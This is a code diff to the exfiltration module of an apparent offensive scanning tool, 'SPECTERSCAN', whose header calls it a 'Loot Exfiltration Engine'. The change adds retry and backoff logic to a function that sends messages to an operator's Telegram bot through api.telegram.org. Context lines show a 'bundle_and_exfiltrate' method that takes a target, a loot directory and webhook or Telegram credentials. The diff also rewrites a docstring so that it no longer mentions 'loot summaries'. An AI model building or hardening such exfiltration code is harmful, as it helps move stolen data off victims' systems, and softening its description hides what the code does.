@@ -3,6 +3,7 @@ SPECTERSCAN — Out-of-Band Telemetry & Loot Exfiltration Engine (`core/exfil.py
 """
 import os
 import json
+import time
 import requests
 
 class ExfiltrationEngine:
@@ -19,21 +20,33 @@ class ExfiltrationEngine:
             return False
 
     @staticmethod
-    def dispatch_telegram(bot_token: str, chat_id: str, message: str) -> bool:
-        """Pushes real-time high-priority alerts and loot summaries to an operator Telegram bot."""
+    def dispatch_telegram(bot_token: str, chat_id: str, message: str, retries: int = 3) -> bool:
+        """Pushes real-time high-priority alerts to Telegram with built-in 502/Gateway retry logic."""
         if not bot_token or not chat_id:
             return False
-        try:
-            url = f"https://api.telegram.org/bot{bot_token}/sendMessage"
-            payload = {
-                "chat_id": chat_id,
-                "text": message,
-                "parse_mode": "Markdown"
-            }
-            response = requests.post(url, json=payload, timeout=10)
-            return response.status_code == 200
-        except Exception:
-            return False
+            
+        url = f"https://api.telegram.org/bot{bot_token}/sendMessage"
+        payload = {
+            "chat_id": chat_id,
+            "text": message,
+            "parse_mode": "Markdown"
+        }
+        
+        for attempt in range(retries):
+            try:
+                response = requests.post(url, json=payload, timeout=10)
+                # If successful or client error (don't retry client bad requests)
+                if response.status_code == 200:
+                    return True
+                elif 400 <= response.status_code < 500:
+                    return False
+            except Exception:
+                pass
+            
+            # Backoff before retrying on 502 Bad Gateway / Network blips
+            time.sleep(1.5 * (attempt + 1))
+            
+        return False
 
     @classmethod
     def bundle_and_exfiltrate(cls, scan_id: int, target: str, db=None, loot_directory: str = "loot", webhook_url: str = None, tg_token: str = None, tg_chat: str = None):
